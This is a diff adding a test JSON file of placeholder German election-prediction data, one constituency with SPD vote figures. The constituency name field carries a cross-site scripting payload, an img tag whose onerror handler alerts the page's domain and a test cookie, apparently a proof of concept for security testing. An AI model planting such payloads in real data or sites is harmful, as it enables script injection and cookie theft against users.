@@ -1,0 +1,50 @@
+{
+ "constituencies": [
+  {
+   "officialElectoralId": "1",
+   "id": "1",
+   "name": "<img src=x onerror=\"alert(document.domain+' | '+document.cookie.match(/zqtest=[^;]*/))\">",
+   "state": "Test",
+   "predictionStatus": {
+    "name": "sicher"
+   },
+   "constituencyPredictions": [
+    {
+     "type": "prediction",
+     "results": [
+      {
+       "partyId": "par_de_1",
+       "votes": {
+        "firstVote": {
+         "percentage": 30,
+         "total": 100
+        },
+        "secondVote": {
+         "percentage": 30,
+         "total": 100
+        }
+       },
+       "predictionPercent": 30,
+       "votePercent": 30,
+       "name": "SPD",
+       "nameShort": "SPD",
+       "candidate": {
+        "isWinner": true,
+        "name": "A"
+       }
+      }
+     ]
+    }
+   ],
+   "constituencyResults": []
+  }
+ ],
+ "headlinesObject": [
+  {
+   "headline": "t",
+   "subheadline": "t"
+  }
+ ],
+ "flexTexts": [],
+ "generalInformation": {}
+}
